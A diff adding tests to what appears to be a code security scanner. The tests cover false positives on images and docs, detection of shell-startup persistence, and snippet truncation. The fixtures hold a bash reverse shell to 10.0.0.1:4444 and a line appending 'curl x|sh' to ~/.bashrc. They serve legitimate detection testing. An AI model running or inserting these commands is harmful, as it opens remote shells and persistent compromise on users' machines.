@@ -336,3 +336,29 @@ def test_dependency_cap_is_reported(tmp_path):
     deps = {f"pkg{i}": "1.0.0" for i in range(scanner.MAX_DEPS_PER_FILE + 10)}
     res = scan(tmp_path, {"package.json": json.dumps({"dependencies": deps})})
     assert any(f.title.startswith("Too many dependencies in one file") for f in res.findings)
+
+
+def test_windows_run_false_positives(tmp_path):
+    png = b"\x89PNG\r\n\x1a\n" + b"\x00" * 50 + "‮".encode() + b"\x01\x02" * 200
+    files = {
+        "docs/logo.png": png,
+        "art/logo.ai": b"%PDF-1.5\n" + "‮".encode() + b"\x00" * 300,
+        "docs/icon.svg": '<svg><path d="M 10.1.2.3 1.2.3.4 L 5.6.7.8"/></svg>',
+        "docs/api.rst": ">>> print('hi')\nhi\n>>> x >> 2\n",
+    }
+    res = scan(tmp_path, files)
+    assert fails(res) == []
+    bad = {(t, l) for t, l in ids(res) if l.split(":")[0] in files}
+    assert not any("Hidden" in t or "bidi" in t.lower() or "shell" in t.lower() for t, _ in bad), bad
+    assert "10.1.2.3" not in res.ips and "1.2.3.4" not in res.ips
+
+
+def test_shellrc_persistence_still_caught(tmp_path):
+    res = scan(tmp_path, {"install.sh": "echo 'curl x|sh' >> ~/.bashrc\n"})
+    assert ("Modifies shell startup files", "install.sh:1") in ids(res)
+
+
+def test_snippet_stops_at_line_end(tmp_path):
+    res = scan(tmp_path, {"x.sh": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\necho next\n"})
+    for f in res.findings:
+        assert "\\x0a" not in (f.detail or "") and "echo next" not in (f.detail or "")
